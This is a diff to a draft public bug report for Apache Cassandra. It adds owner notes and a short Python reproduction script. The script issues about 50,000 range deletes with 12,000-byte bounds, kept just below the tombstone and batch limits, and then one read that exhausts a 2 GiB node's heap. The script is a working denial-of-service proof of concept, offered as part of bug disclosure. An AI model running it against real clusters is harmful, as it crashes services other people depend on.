@@ -2,6 +2,13 @@
 
 ## Notes for the owner (not part of the report)
 
+- **Owner review 2026-12-12 (O2):** added a ~25-line Python reproduction (official `cassandra-driver`; same bound
+  shape, range count and batching idea as the case `harness/B16Load.java`; batches of 20 as in the runs —
+  syntax-checked only, not run in this form). Settled as suggested: keep the c = 8 control clause; the 65,536-B bound
+  flush failure stays out (separate lead, `experiments/OOM-exp/cassandra/leads/range-delete-64k-bound-flush.md`, being
+  checked read-only); no x86 run; single-node claim only; check the JIRA component in the create form. Account line
+  waits on the JIRA real-name decision (`FIRST-WAVE.md`). On the day of sending: re-check trunk; convert to JIRA markup.
+
 - Channel and address / JIRA project: **public JIRA**, project CASSANDRA. Not a security@ case: with
   `PasswordAuthenticator` + `CassandraAuthorizer` on, a client that has not logged in is refused before any statement is
   parsed (`QUERY` before STARTUP → `0x000a`), and the trigger needs `MODIFY` + `SELECT` on a table
@@ -102,4 +109,31 @@ default, and a marker-level cancellation check.
 marker bounds not discussed); CASSANDRA-12707 (2.x tombstone OOM, different holder); CASSANDRA-9205 (replicas scanning
 after timeout, older read path).
 
-A reproduction program is available on request.
+*Reproduction program* (Python, DataStax `cassandra-driver`; run as the `MODIFY` + `SELECT` role against a node with
+`MAX_HEAP_SIZE=2G`; the keyspace `ks` and table `t (pk int, ck text, v int, PRIMARY KEY (pk, ck))` created beforehand):
+
+```python
+import sys
+from cassandra.auth import PlainTextAuthProvider
+from cassandra.cluster import Cluster
+from cassandra.query import BatchStatement, BatchType
+
+host, user, password = sys.argv[1:4]
+session = Cluster([host], auth_provider=PlainTextAuthProvider(user, password)).connect("ks")
+
+def bound(i, c, size=12000):            # 12,000-byte clustering bound, ranges do not overlap
+    head = "%06d%s" % (i, c)
+    return head + "x" * (size - len(head))
+
+delete = session.prepare("DELETE FROM t WHERE pk = 0 AND ck >= ? AND ck <= ?")
+ranges = 49999                           # 99,998 markers, below tombstone_failure_threshold (100,000)
+for start in range(0, ranges, 20):       # unlogged single-partition batches of 20 (~480 KB, below batch_size_fail_threshold)
+    batch = BatchStatement(batch_type=BatchType.UNLOGGED)
+    for i in range(start, min(ranges, start + 20)):
+        batch.add(delete, (bound(i, "a"), bound(i, "b")))
+    session.execute(batch)
+
+session.execute("SELECT * FROM t WHERE pk = 0")   # the replica builds a > 1 GiB response -> OOM at 2 GiB
+```
+
+Control: `size=1000` (no OOM for a single read). The Java load program we used is available on request.
